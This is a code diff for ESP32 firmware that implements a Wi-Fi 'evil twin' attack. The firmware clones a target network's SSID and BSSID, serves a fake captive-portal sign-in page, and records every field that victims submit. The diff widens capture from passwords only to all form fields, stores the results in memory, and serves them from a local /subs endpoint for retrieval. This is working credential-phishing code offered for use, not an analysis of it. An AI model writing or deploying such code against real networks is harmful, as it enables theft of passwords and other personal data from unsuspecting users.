@@ -15,14 +15,12 @@
 
 #include "evil_twin.h"
 
-#include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 
 #include "esp_err.h"
 #include "esp_heap_caps.h"
 #include "esp_log.h"
-#include "esp_netif.h"
 #include "freertos/FreeRTOS.h"
 #include "freertos/semphr.h"
 #include "freertos/task.h"
@@ -30,8 +28,9 @@
 #include "sys_prio.h"
 
 #include "cJSON.h"
-#include "dns_server.h"
+#include "captive_portal_service.h"
 #include "http_server_service.h"
+#include "session_manager.h"
 #include "spi_protocol.h"
 #include "storage_assets.h"
 #include "tos_flash_paths.h"
@@ -39,21 +38,26 @@
 
 static const char *TAG = "EVIL_TWIN";
 
-#define PATH_HTML_INDEX          FLASH_CAPTIVE_HTML_INDEX
-#define PATH_HTML_THANKS         FLASH_CAPTIVE_HTML_THANKS
-#define TMPL_SLOT_COUNT          2U
-#define TMPL_BUF_MAX             SPI_WIFI_EVIL_TWIN_TMPL_MAX_SIZE
-#define STORAGE_MUTEX_TIMEOUT_MS 5000U
-#define ATTACK_START_DELAY_MS    1000U
-#define MAX_PASSWORD_LEN         64U
-#define MAX_CAPTURES             32U
-#define POST_BODY_MAX            512U
-#define TEMPLATE_PATH_MAX        128U
-#define SSID_BUF_MAX             33U
-#define CONTENT_TYPE_HTML_UTF8   "text/html; charset=utf-8"
-#define CONTENT_TYPE_JSON_UTF8   "application/json; charset=utf-8"
-#define CACHE_CTRL_NO_STORE      "no-cache, no-store, must-revalidate"
-#define START_TASK_STACK_BYTES   4096U
+#define PATH_HTML_INDEX             FLASH_CAPTIVE_HTML_INDEX
+#define PATH_HTML_THANKS            FLASH_CAPTIVE_HTML_THANKS
+#define TMPL_SLOT_COUNT             2U
+#define TMPL_BUF_MAX                SPI_WIFI_EVIL_TWIN_TMPL_MAX_SIZE
+#define STORAGE_MUTEX_TIMEOUT_MS    5000U
+#define ATTACK_START_DELAY_MS       1000U
+#define MAX_SUBMISSIONS             32U
+#define SUBMISSION_FIELD_MAX        16U
+#define SUBMISSION_KEY_MAX          64U
+#define SUBMISSION_VALUE_MAX        256U
+#define SUBMISSION_PAIR_MAX         1024U
+#define SUBMISSION_JSON_MAX         2048U
+#define POST_BODY_MAX               4096U
+#define TEMPLATE_PATH_MAX           128U
+#define SSID_BUF_MAX                33U
+#define CONTENT_TYPE_HTML_UTF8      "text/html; charset=utf-8"
+#define CONTENT_TYPE_JSON_UTF8      "application/json; charset=utf-8"
+#define CACHE_CTRL_NO_STORE         "no-cache, no-store, must-revalidate"
+#define START_TASK_STACK_BYTES      4096U
+#define THANK_YOU_AUTO_CLOSE_SCRIPT "<script>setTimeout(function(){window.close();},3000);</script>"
 
 typedef struct {
   char *buf;
@@ -68,42 +72,62 @@ typedef struct {
 } evil_twin_utf8_validator_t;
 
 typedef struct {
-  char items[MAX_CAPTURES][MAX_PASSWORD_LEN];
+  char *items[MAX_SUBMISSIONS];
+  size_t lengths[MAX_SUBMISSIONS];
   size_t count;
-} evil_twin_capture_list_t;
+} evil_twin_submission_list_t;
+
+typedef struct {
+  char ssid[SSID_BUF_MAX];
+  char template_path[TEMPLATE_PATH_MAX];
+  uint8_t bssid[SPI_WIFI_EVIL_TWIN_BSSID_LEN];
+  bool has_bssid;
+  uint32_t generation;
+} evil_twin_start_task_arg_t;
 
 static portMUX_TYPE s_init_lock = portMUX_INITIALIZER_UNLOCKED;
 static SemaphoreHandle_t s_storage_mutex = NULL;
 static char s_current_template_path[TEMPLATE_PATH_MAX] = PATH_HTML_INDEX;
-static bool s_has_password = false;
-static char s_last_password[MAX_PASSWORD_LEN];
-static evil_twin_capture_list_t *s_captures = NULL;
+static evil_twin_submission_list_t *s_submissions = NULL;
 
 static evil_twin_slot_t s_slots[TMPL_SLOT_COUNT];
 static uint8_t s_active_slot = SPI_WIFI_EVIL_TWIN_TMPL_INDEX;
 
-static char s_pending_ssid[SSID_BUF_MAX];
-static char s_pending_template[TEMPLATE_PATH_MAX];
-static char s_captive_portal_uri[32];
+static portMUX_TYPE s_attack_state_lock = portMUX_INITIALIZER_UNLOCKED;
+static uint32_t s_attack_generation = 0U;
+static uint32_t s_running_generation = 0U;
 
 static bool ensure_storage_mutex(void);
 static void free_slot_locked(uint8_t slot);
-static void free_captures_locked(void);
+static void free_submissions_locked(void);
 static bool utf8_feed(evil_twin_utf8_validator_t *state, const uint8_t *buf, size_t len);
 static bool utf8_finish(const evil_twin_utf8_validator_t *state);
 static bool template_is_valid_utf8(const char *buf, size_t size);
 static int hex_value(char ch);
 static void url_decode(const char *src, char *out_dst, size_t dst_size);
-static void record_capture_locked(const char *password);
+static bool
+build_submission_json(const char *body, size_t body_len, char **out_json, size_t *out_len);
+static bool record_submission_locked(const char *submission_json, size_t submission_len);
 static esp_err_t send_portal_html(httpd_req_t *req, uint8_t slot, const char *fallback_path);
 static esp_err_t submit_post_handler(httpd_req_t *req);
-static esp_err_t passwords_get_handler(httpd_req_t *req);
+static esp_err_t submissions_get_handler(httpd_req_t *req);
 static esp_err_t captive_portal_get_handler(httpd_req_t *req);
-static esp_err_t captive_404_handler(httpd_req_t *req, httpd_err_code_t err);
-static void register_evil_twin_handlers(void);
+static esp_err_t start_evil_twin_portal(void);
+static bool evil_twin_claim_start_generation(uint32_t generation);
+static bool evil_twin_release_start_generation(uint32_t generation);
+static esp_err_t
+send_portal_html_response(httpd_req_t *req, const char *html, size_t size, bool auto_close);
 
-void evil_twin_start_attack(const char *ssid) {
-  evil_twin_start_attack_with_template(ssid, PATH_HTML_INDEX);
+esp_err_t evil_twin_start_attack(const char *ssid) {
+  return evil_twin_start_attack_with_bssid(ssid, NULL);
+}
+
+esp_err_t evil_twin_start_attack_with_bssid(const char *ssid, const uint8_t *bssid) {
+  return evil_twin_start_attack_with_template_bssid(ssid, PATH_HTML_INDEX, bssid);
+}
+
+esp_err_t evil_twin_start_attack_with_template(const char *ssid, const char *template_path) {
+  return evil_twin_start_attack_with_template_bssid(ssid, template_path, NULL);
 }
 
 // Bringing the portal up (Wi-Fi stop/AP switch + settle delay + DNS/HTTP start)
@@ -112,68 +136,73 @@ void evil_twin_start_attack(const char *ssid) {
 // watchdog tears the portal down. Do the heavy start on a task so the dispatch
 // returns immediately with the session id.
 static void evil_twin_start_task(void *arg) {
-  (void)arg;
-  evil_twin_start_attack_with_template(s_pending_ssid,
-                                       s_pending_template[0] ? s_pending_template : NULL);
+  evil_twin_start_task_arg_t *start_arg = (evil_twin_start_task_arg_t *)arg;
+  if (start_arg == NULL) {
+    vTaskDelete(NULL);
+    return;
+  }
+  if (evil_twin_claim_start_generation(start_arg->generation)) {
+    esp_err_t start_error = evil_twin_start_attack_with_template_bssid(
+        start_arg->ssid,
+        start_arg->template_path[0] ? start_arg->template_path : NULL,
+        start_arg->has_bssid ? start_arg->bssid : NULL);
+    if (start_error != ESP_OK)
+      (void)session_manager_stop_active();
+    if (evil_twin_release_start_generation(start_arg->generation)) {
+      captive_portal_service_stop();
+      wifi_service_stop_hotspot();
+    }
+  }
+  free(start_arg);
   vTaskDelete(NULL);
 }
 
-void evil_twin_start_attack_async(const char *ssid, const char *template_path) {
-  if (ssid == NULL)
-    return;
-  strncpy(s_pending_ssid, ssid, sizeof(s_pending_ssid) - 1);
-  s_pending_ssid[sizeof(s_pending_ssid) - 1] = '\0';
-  if (template_path != NULL) {
-    strncpy(s_pending_template, template_path, sizeof(s_pending_template) - 1);
-    s_pending_template[sizeof(s_pending_template) - 1] = '\0';
-  } else {
-    s_pending_template[0] = '\0';
-  }
-  xTaskCreatePinnedToCore(evil_twin_start_task,
-                          "evil_start",
-                          START_TASK_STACK_BYTES,
-                          NULL,
-                          SYS_PRIO_SERVICE_LO,
-                          NULL,
-                          SYS_CORE_MAIN);
+esp_err_t evil_twin_start_attack_async(const char *ssid, const char *template_path) {
+  return evil_twin_start_attack_async_with_bssid(ssid, template_path, NULL);
 }
 
-// RFC 7710 (DHCP option 114): advertise the captive-portal URL in the DHCP offer.
-// Modern clients - notably Samsung One UI, which ignores the HTTP/HTTPS probe
-// heuristics and just reports "connected, no internet" - read this and surface the
-// sign-in page directly. The URI buffer must stay alive: esp_netif stores the
-// pointer, not a copy.
-static void set_captive_portal_dhcp_option(void) {
-  esp_netif_t *netif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
-  if (netif == NULL) {
-    ESP_LOGW(TAG, "AP netif not found; cannot set DHCP captive-portal option");
-    return;
-  }
-  esp_netif_ip_info_t ip_info;
-  if (esp_netif_get_ip_info(netif, &ip_info) != ESP_OK)
-    return;
-  snprintf(
-      s_captive_portal_uri, sizeof(s_captive_portal_uri), "http://" IPSTR, IP2STR(&ip_info.ip));
-
-  esp_netif_dhcps_stop(netif);
-  esp_err_t err = esp_netif_dhcps_option(netif,
-                                         ESP_NETIF_OP_SET,
-                                         ESP_NETIF_CAPTIVEPORTAL_URI,
-                                         s_captive_portal_uri,
-                                         strlen(s_captive_portal_uri));
-  esp_netif_dhcps_start(netif);
-  ESP_LOGI(TAG,
-           "DHCP captive-portal URI (option 114): %s (%s)",
-           s_captive_portal_uri,
-           esp_err_to_name(err));
-}
-
-void evil_twin_start_attack_with_template(const char *ssid, const char *template_path) {
+esp_err_t evil_twin_start_attack_async_with_bssid(const char *ssid,
+                                                  const char *template_path,
+                                                  const uint8_t *bssid) {
   if (ssid == NULL || ssid[0] == '\0')
-    return;
+    return ESP_ERR_INVALID_ARG;
+  evil_twin_start_task_arg_t *start_arg = calloc(1U, sizeof(*start_arg));
+  if (start_arg == NULL) {
+    ESP_LOGE(TAG, "Failed to allocate Evil Twin start task context");
+    return ESP_ERR_NO_MEM;
+  }
+  strncpy(start_arg->ssid, ssid, sizeof(start_arg->ssid) - 1U);
+  if (template_path != NULL) {
+    strncpy(start_arg->template_path, template_path, sizeof(start_arg->template_path) - 1U);
+  }
+  start_arg->has_bssid = bssid != NULL;
+  if (start_arg->has_bssid)
+    memcpy(start_arg->bssid, bssid, SPI_WIFI_EVIL_TWIN_BSSID_LEN);
+  portENTER_CRITICAL(&s_attack_state_lock);
+  start_arg->generation = ++s_attack_generation;
+  portEXIT_CRITICAL(&s_attack_state_lock);
+  if (xTaskCreatePinnedToCore(evil_twin_start_task,
+                              "evil_start",
+                              START_TASK_STACK_BYTES,
+                              start_arg,
+                              SYS_PRIO_SERVICE_LO,
+                              NULL,
+                              SYS_CORE_MAIN) != pdPASS) {
+    ESP_LOGE(TAG, "Failed to create Evil Twin start task");
+    free(start_arg);
+    return ESP_ERR_NO_MEM;
+  }
+  return ESP_OK;
+}
+
+esp_err_t evil_twin_start_attack_with_template_bssid(const char *ssid,
+                                                     const char *template_path,
+                                                     const uint8_t *bssid) {
+  if (ssid == NULL || ssid[0] == '\0')
+    return ESP_ERR_INVALID_ARG;
   if (!ensure_storage_mutex()) {
     ESP_LOGE(TAG, "Failed to create storage mutex");
-    return;
+    return ESP_ERR_NO_MEM;
   }
   ESP_LOGI(TAG, "Starting Evil Twin: %s", ssid);
 
@@ -186,68 +215,113 @@ void evil_twin_start_attack_with_template(const char *ssid, const char *template
         (template_path != NULL && template_path[0] != '\0') ? template_path : PATH_HTML_INDEX;
     strncpy(s_current_template_path, path, sizeof(s_current_template_path) - 1);
     s_current_template_path[sizeof(s_current_template_path) - 1] = '\0';
-    s_has_password = false;
-    s_last_password[0] = '\0';
-    free_captures_locked();
+    free_submissions_locked();
     xSemaphoreGive(s_storage_mutex);
   }
 
-  wifi_service_change_to_hotspot(ssid);
-  set_captive_portal_dhcp_option();
-  start_dns_server();
+  esp_err_t wifi_err = wifi_service_change_to_hotspot_with_bssid(ssid, bssid);
+  if (wifi_err != ESP_OK) {
+    ESP_LOGE(TAG, "Failed to start Evil Twin hotspot: %s", esp_err_to_name(wifi_err));
+    return wifi_err;
+  }
   vTaskDelay(pdMS_TO_TICKS(ATTACK_START_DELAY_MS));
 
-  register_evil_twin_handlers();
+  esp_err_t portal_err = start_evil_twin_portal();
+  if (portal_err != ESP_OK) {
+    ESP_LOGE(TAG, "Failed to start captive portal: %s", esp_err_to_name(portal_err));
+    wifi_service_stop_hotspot();
+    return portal_err;
+  }
   ESP_LOGI(TAG, "Attack active and Mutex ready.");
+  return ESP_OK;
 }
 
 void evil_twin_stop_attack(void) {
-  stop_http_server();
-  stop_dns_server();
+  portENTER_CRITICAL(&s_attack_state_lock);
+  s_attack_generation++;
+  portEXIT_CRITICAL(&s_attack_state_lock);
+  captive_portal_service_stop();
+  wifi_service_stop_hotspot();
   if (ensure_storage_mutex() &&
       xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) == pdTRUE) {
     for (uint8_t slot = 0; slot < TMPL_SLOT_COUNT; ++slot)
       free_slot_locked(slot);
     s_active_slot = SPI_WIFI_EVIL_TWIN_TMPL_INDEX;
-    free_captures_locked();
-    s_has_password = false;
-    s_last_password[0] = '\0';
+    free_submissions_locked();
     xSemaphoreGive(s_storage_mutex);
   }
   ESP_LOGI(TAG, "Evil Twin logic stopped.");
 }
 
-void evil_twin_reset_capture(void) {
+static bool evil_twin_claim_start_generation(uint32_t generation) {
+  portENTER_CRITICAL(&s_attack_state_lock);
+  bool can_start = s_attack_generation == generation;
+  if (can_start)
+    s_running_generation = generation;
+  portEXIT_CRITICAL(&s_attack_state_lock);
+  return can_start;
+}
+
+static bool evil_twin_release_start_generation(uint32_t generation) {
+  portENTER_CRITICAL(&s_attack_state_lock);
+  bool owns_start = s_running_generation == generation;
+  bool should_cleanup = owns_start && s_attack_generation != generation;
+  if (owns_start)
+    s_running_generation = 0U;
+  portEXIT_CRITICAL(&s_attack_state_lock);
+  return should_cleanup;
+}
+
+void evil_twin_reset_submissions(void) {
   if (!ensure_storage_mutex())
     return;
   if (xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) == pdTRUE) {
-    s_has_password = false;
-    s_last_password[0] = '\0';
-    free_captures_locked();
+    free_submissions_locked();
     xSemaphoreGive(s_storage_mutex);
   }
 }
 
-bool evil_twin_has_password(void) {
-  bool has = false;
+size_t evil_twin_get_submission_count(void) {
+  size_t count = 0;
   if (ensure_storage_mutex() &&
       xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) == pdTRUE) {
-    has = s_has_password;
+    if (s_submissions != NULL)
+      count = s_submissions->count;
     xSemaphoreGive(s_storage_mutex);
   }
-  return has;
+  return count;
 }
 
-void evil_twin_get_last_password(char *out, size_t len) {
-  if (out == NULL || len == 0)
-    return;
-  out[0] = '\0';
-  if (ensure_storage_mutex() &&
-      xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) == pdTRUE) {
-    strncpy(out, s_last_password, len - 1);
-    out[len - 1] = '\0';
+esp_err_t evil_twin_get_submission_chunk(size_t index,
+                                         size_t offset,
+                                         uint8_t *out,
+                                         size_t capacity,
+                                         size_t *out_len,
+                                         size_t *out_total_size) {
+  if (out == NULL || capacity == 0 || out_len == NULL || out_total_size == NULL)
+    return ESP_ERR_INVALID_ARG;
+  *out_len = 0;
+  *out_total_size = 0;
+  if (!ensure_storage_mutex())
+    return ESP_ERR_NO_MEM;
+  if (xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) != pdTRUE)
+    return ESP_ERR_TIMEOUT;
+  if (s_submissions == NULL || index >= s_submissions->count) {
     xSemaphoreGive(s_storage_mutex);
+    return ESP_ERR_NOT_FOUND;
   }
+  size_t total_size = s_submissions->lengths[index];
+  if (offset >= total_size) {
+    xSemaphoreGive(s_storage_mutex);
+    return ESP_ERR_INVALID_ARG;
+  }
+  size_t remaining = total_size - offset;
+  size_t copy_size = (remaining < capacity) ? remaining : capacity;
+  memcpy(out, s_submissions->items[index] + offset, copy_size);
+  *out_len = copy_size;
+  *out_total_size = total_size;
+  xSemaphoreGive(s_storage_mutex);
+  return ESP_OK;
 }
 
 esp_err_t evil_twin_tmpl_begin(uint16_t total_size) {
@@ -377,10 +451,12 @@ static void free_slot_locked(uint8_t slot) {
   s_slots[slot].offset = 0;
 }
 
-static void free_captures_locked(void) {
-  if (s_captures != NULL) {
-    free(s_captures);
-    s_captures = NULL;
+static void free_submissions_locked(void) {
+  if (s_submissions != NULL) {
+    for (size_t index = 0; index < s_submissions->count; index++)
+      free(s_submissions->items[index]);
+    free(s_submissions);
+    s_submissions = NULL;
   }
 }
 
@@ -481,23 +557,95 @@ static void url_decode(const char *src, char *out_dst, size_t dst_size) {
   out_dst[out_pos] = '\0';
 }
 
-static void record_capture_locked(const char *password) {
-  strncpy(s_last_password, password, sizeof(s_last_password) - 1);
-  s_last_password[sizeof(s_last_password) - 1] = '\0';
-  s_has_password = true;
-
-  if (s_captures == NULL) {
-    s_captures = heap_caps_calloc(1, sizeof(*s_captures), MALLOC_CAP_SPIRAM | MALLOC_CAP_8BIT);
-    if (s_captures == NULL) {
-      ESP_LOGE(TAG, "Failed to allocate capture buffer in PSRAM");
-      return;
+static bool record_submission_locked(const char *submission_json, size_t submission_len) {
+  if (submission_json == NULL || submission_len == 0 || submission_len > SUBMISSION_JSON_MAX)
+    return false;
+  if (s_submissions == NULL) {
+    s_submissions =
+        heap_caps_calloc(1, sizeof(*s_submissions), MALLOC_CAP_SPIRAM | MALLOC_CAP_8BIT);
+    if (s_submissions == NULL) {
+      ESP_LOGE(TAG, "Failed to allocate submission buffer in PSRAM");
+      return false;
     }
   }
-  if (s_captures->count < MAX_CAPTURES) {
-    strncpy(s_captures->items[s_captures->count], password, MAX_PASSWORD_LEN - 1);
-    s_captures->items[s_captures->count][MAX_PASSWORD_LEN - 1] = '\0';
-    s_captures->count++;
+  if (s_submissions->count >= MAX_SUBMISSIONS) {
+    ESP_LOGW(TAG, "Submission buffer full (%u records)", MAX_SUBMISSIONS);
+    return false;
   }
+  char *copy = heap_caps_malloc(submission_len + 1U, MALLOC_CAP_SPIRAM | MALLOC_CAP_8BIT);
+  if (copy == NULL) {
+    ESP_LOGE(TAG, "Failed to allocate submission in PSRAM");
+    return false;
+  }
+  memcpy(copy, submission_json, submission_len);
+  copy[submission_len] = '\0';
+  s_submissions->items[s_submissions->count] = copy;
+  s_submissions->lengths[s_submissions->count] = submission_len;
+  s_submissions->count++;
+  return true;
+}
+
+static bool
+build_submission_json(const char *body, size_t body_len, char **out_json, size_t *out_len) {
+  if (body == NULL || body_len == 0 || out_json == NULL || out_len == NULL)
+    return false;
+  *out_json = NULL;
+  *out_len = 0;
+
+  cJSON *fields = cJSON_CreateObject();
+  if (fields == NULL)
+    return false;
+
+  size_t field_count = 0;
+  size_t offset = 0;
+  bool is_valid = true;
+  while (offset < body_len && field_count < SUBMISSION_FIELD_MAX) {
+    size_t end = offset;
+    while (end < body_len && body[end] != '&')
+      end++;
+    size_t pair_len = end - offset;
+    if (pair_len == 0 || pair_len >= SUBMISSION_PAIR_MAX) {
+      is_valid = false;
+      break;
+    }
+
+    char pair[SUBMISSION_PAIR_MAX];
+    memcpy(pair, body + offset, pair_len);
+    pair[pair_len] = '\0';
+    char *equals = strchr(pair, '=');
+    if (equals == NULL || equals == pair) {
+      is_valid = false;
+      break;
+    }
+    *equals = '\0';
+    char key[SUBMISSION_KEY_MAX];
+    char value[SUBMISSION_VALUE_MAX];
+    url_decode(pair, key, sizeof(key));
+    url_decode(equals + 1, value, sizeof(value));
+    if (key[0] == '\0' || cJSON_AddStringToObject(fields, key, value) == NULL) {
+      is_valid = false;
+      break;
+    }
+    field_count++;
+    offset = (end < body_len) ? end + 1U : end;
+  }
+  if (offset < body_len || field_count == 0)
+    is_valid = false;
+
+  if (is_valid) {
+    char *json = cJSON_PrintUnformatted(fields);
+    if (json != NULL) {
+      size_t json_len = strlen(json);
+      if (json_len > 0 && json_len <= SUBMISSION_JSON_MAX) {
+        *out_json = json;
+        *out_len = json_len;
+      } else {
+        free(json);
+      }
+    }
+  }
+  cJSON_Delete(fields);
+  return *out_json != NULL;
 }
 
 static esp_err_t send_portal_html(httpd_req_t *req, uint8_t slot, const char *fallback_path) {
@@ -510,8 +658,8 @@ static esp_err_t send_portal_html(httpd_req_t *req, uint8_t slot, const char *fa
       xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) == pdTRUE) {
     if (slot < TMPL_SLOT_COUNT && s_slots[slot].buf != NULL && s_slots[slot].size > 0 &&
         s_slots[slot].offset >= s_slots[slot].size) {
-      esp_err_t err =
-          http_service_send_response(req, s_slots[slot].buf, (ssize_t)s_slots[slot].size);
+      esp_err_t err = send_portal_html_response(
+          req, s_slots[slot].buf, s_slots[slot].size, slot == SPI_WIFI_EVIL_TWIN_TMPL_THANKS);
       xSemaphoreGive(s_storage_mutex);
       return err;
     }
@@ -531,7 +679,8 @@ static esp_err_t send_portal_html(httpd_req_t *req, uint8_t slot, const char *fa
   size_t size = 0;
   char *html = (char *)storage_assets_load_file(path_copy, &size);
   if (html != NULL) {
-    esp_err_t err = http_service_send_response(req, html, (ssize_t)size);
+    esp_err_t err =
+        send_portal_html_response(req, html, size, slot == SPI_WIFI_EVIL_TWIN_TMPL_THANKS);
     free(html);
     return err;
   }
@@ -539,12 +688,44 @@ static esp_err_t send_portal_html(httpd_req_t *req, uint8_t slot, const char *fa
   return ESP_FAIL;
 }
 
+static esp_err_t
+send_portal_html_response(httpd_req_t *req, const char *html, size_t size, bool auto_close) {
+  if (!auto_close)
+    return http_service_send_response(req, html, (ssize_t)size);
+
+  const char *script = THANK_YOU_AUTO_CLOSE_SCRIPT;
+  size_t script_size = strlen(script);
+  if (size > SIZE_MAX - script_size - 1U)
+    return http_service_send_error(req, HTTP_STATUS_INTERNAL_ERROR_500, "Portal HTML too large");
+
+  size_t response_size = size + script_size;
+  char *response = heap_caps_malloc(response_size + 1U, MALLOC_CAP_SPIRAM | MALLOC_CAP_8BIT);
+  if (response == NULL) {
+    ESP_LOGE(TAG, "Failed to allocate thank-you response");
+    return http_service_send_error(req, HTTP_STATUS_INTERNAL_ERROR_500, "Portal unavailable");
+  }
+  memcpy(response, html, size);
+  memcpy(response + size, script, script_size);
+  response[response_size] = '\0';
+
+  esp_err_t err = http_service_send_response(req, response, (ssize_t)response_size);
+  heap_caps_free(response);
+  return err;
+}
+
 static esp_err_t submit_post_handler(httpd_req_t *req) {
-  char buf[POST_BODY_MAX];
+  char *buf = NULL;
+  char *submission_json = NULL;
+  esp_err_t result = ESP_FAIL;
   size_t total = 0;
-  size_t expected = (req->content_len > 0 && (size_t)req->content_len < sizeof(buf))
-                        ? (size_t)req->content_len
-                        : sizeof(buf) - 1U;
+  if (req == NULL || req->content_len <= 0 || (size_t)req->content_len > POST_BODY_MAX)
+    return http_service_send_error(req, HTTP_STATUS_BAD_REQUEST_400, "Submission too large");
+  size_t expected = (size_t)req->content_len;
+  buf = heap_caps_malloc(expected + 1U, MALLOC_CAP_SPIRAM | MALLOC_CAP_8BIT);
+  if (buf == NULL) {
+    ESP_LOGE(TAG, "Failed to allocate POST body in PSRAM");
+    return http_service_send_error(req, HTTP_STATUS_INTERNAL_ERROR_500, "Submission unavailable");
+  }
   while (total < expected) {
     int ret = httpd_req_recv(req, buf + total, expected - total);
     if (ret == HTTPD_SOCK_ERR_TIMEOUT)
@@ -553,28 +734,35 @@ static esp_err_t submit_post_handler(httpd_req_t *req) {
       break;
     total += (size_t)ret;
   }
-  if (total == 0)
-    return ESP_FAIL;
+  if (total != expected)
+    goto cleanup;
   buf[total] = '\0';
 
-  char encoded[MAX_PASSWORD_LEN * 3] = {0};
-  if (http_service_query_key_value(buf, "password", encoded, sizeof(encoded)) == ESP_OK) {
-    char password[MAX_PASSWORD_LEN] = {0};
-    url_decode(encoded, password, sizeof(password));
-    if (password[0] != '\0' && ensure_storage_mutex() &&
-        xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) == pdTRUE) {
-      // Keep captured passwords in RAM only on C5; P4 pulls them over SPI and
-      // persists them to /sdcard/wifi/captive_portal/passwords.json.
-      record_capture_locked(password);
-      xSemaphoreGive(s_storage_mutex);
-      ESP_LOGI(TAG, "Password captured (held in RAM for P4 pull)");
-    }
+  size_t submission_len = 0;
+  if (!build_submission_json(buf, total, &submission_json, &submission_len)) {
+    result = http_service_send_error(req, HTTP_STATUS_BAD_REQUEST_400, "Invalid submission");
+    goto cleanup;
   }
+  bool stored = false;
+  if (ensure_storage_mutex() &&
+      xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) == pdTRUE) {
+    stored = record_submission_locked(submission_json, submission_len);
+    xSemaphoreGive(s_storage_mutex);
+  }
+  if (!stored) {
+    result = http_service_send_error(req, HTTP_STATUS_INTERNAL_ERROR_500, "Submission buffer full");
+    goto cleanup;
+  }
+  ESP_LOGI(TAG, "Submission captured in PSRAM (%u bytes)", (unsigned)submission_len);
+  result = send_portal_html(req, SPI_WIFI_EVIL_TWIN_TMPL_THANKS, PATH_HTML_THANKS);
 
-  return send_portal_html(req, SPI_WIFI_EVIL_TWIN_TMPL_THANKS, PATH_HTML_THANKS);
+cleanup:
+  free(submission_json);
+  free(buf);
+  return result;
 }
 
-static esp_err_t passwords_get_handler(httpd_req_t *req) {
+static esp_err_t submissions_get_handler(httpd_req_t *req) {
   if (!http_service_request_is_loopback(req))
     return http_service_send_error(req, HTTP_STATUS_FORBIDDEN_403, "Local access required");
   httpd_resp_set_type(req, CONTENT_TYPE_JSON_UTF8);
@@ -584,15 +772,13 @@ static esp_err_t passwords_get_handler(httpd_req_t *req) {
   char *json_str = NULL;
   if (ensure_storage_mutex() &&
       xSemaphoreTake(s_storage_mutex, pdMS_TO_TICKS(STORAGE_MUTEX_TIMEOUT_MS)) == pdTRUE) {
-    if (s_captures != NULL && s_captures->count > 0) {
+    if (s_submissions != NULL && s_submissions->count > 0) {
       cJSON *root = cJSON_CreateArray();
       if (root != NULL) {
-        for (size_t i = 0; i < s_captures->count; ++i) {
-          cJSON *entry = cJSON_CreateObject();
-          if (entry != NULL) {
-            cJSON_AddStringToObject(entry, "password", s_captures->items[i]);
+        for (size_t i = 0; i < s_submissions->count; ++i) {
+          cJSON *entry = cJSON_Parse(s_submissions->items[i]);
+          if (entry != NULL)
             cJSON_AddItemToArray(root, entry);
-          }
         }
         json_str = cJSON_PrintUnformatted(root);
         cJSON_Delete(root);
@@ -618,34 +804,17 @@ static esp_err_t captive_portal_get_handler(httpd_req_t *req) {
   return send_portal_html(req, SPI_WIFI_EVIL_TWIN_TMPL_INDEX, NULL);
 }
 
-static esp_err_t captive_404_handler(httpd_req_t *req, httpd_err_code_t err) {
-  (void)err;
-  ESP_LOGI(TAG, "http-404: %s method=%d -> 303 /", req->uri, req->method);
-  // IDF captive_portal example parity: funnel every unmatched request to the root
-  // with a 303 See Other AND a body. The example notes a bare redirect is not
-  // enough - iOS (and stricter clients) need content in the response to flag a
-  // portal. The OS probe (/generate_204, ...) sees the redirect instead of its
-  // expected marker and pops the sign-in page.
-  httpd_resp_set_status(req, "303 See Other");
-  httpd_resp_set_hdr(req, "Location", "/");
-  httpd_resp_set_hdr(req, "Connection", "close");
-  httpd_resp_send(req, "Redirect to the captive portal", HTTPD_RESP_USE_STRLEN);
-  return ESP_OK;
-}
-
-static void register_evil_twin_handlers(void) {
-  start_web_server();
-  httpd_uri_t submit_uri = {.uri = "/submit", .method = HTTP_POST, .handler = submit_post_handler};
-  http_service_register_uri(&submit_uri);
-
-  httpd_uri_t passwords_uri = {
-      .uri = "/passwords", .method = HTTP_GET, .handler = passwords_get_handler};
-  http_service_register_uri(&passwords_uri);
-
-  httpd_uri_t root_uri = {.uri = "/", .method = HTTP_GET, .handler = captive_portal_get_handler};
-  http_service_register_uri(&root_uri);
-
-  // No "/*" catch-all: unmatched paths (the OS probes) fall through to the 404
-  // handler, which 303-redirects them to "/" like the IDF example does.
-  http_service_register_404_handler(captive_404_handler);
+static esp_err_t start_evil_twin_portal(void) {
+  static const httpd_uri_t routes[] = {
+      {.uri = "/submit", .method = HTTP_POST, .handler = submit_post_handler},
+      {.uri = "/subs", .method = HTTP_GET, .handler = submissions_get_handler},
+      {.uri = "/", .method = HTTP_GET, .handler = captive_portal_get_handler},
+  };
+  const captive_portal_service_config_t config = {
+      .routes = routes,
+      .route_count = sizeof(routes) / sizeof(routes[0]),
+      .portal_handler = captive_portal_get_handler,
+      .portal_path = "/",
+  };
+  return captive_portal_service_start(&config);
 }
